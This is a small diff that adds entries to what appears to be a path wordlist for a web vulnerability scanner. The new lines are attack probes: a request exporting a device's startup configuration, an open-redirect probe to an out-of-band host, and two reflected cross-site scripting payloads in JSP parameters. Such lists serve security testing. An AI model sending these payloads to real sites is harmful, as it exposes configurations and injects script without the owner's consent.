@@ -228,3 +228,9 @@
 /%3f
 /@vite/client
 /@id/__vite-browser-external:{{marker}}%60
+/cgi-bin/export-cgi?category=config&arg0=startup-config.conf
+{{endpoints}}
+/{{randstr}}
+/html/common/forward_jsp.jsp?FORWARD_URL=http://oast.me%EF%BF%BD@localhost
+/o/marketplace-app-manager-web/icon.jsp?iconURL=https:///%22%3E%3Cimg%20src=x%20onerror=alert(document.domain)%3E
+/o/blogs-web/blogs/entry_cover_image_caption.jsp?coverImageURL=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E
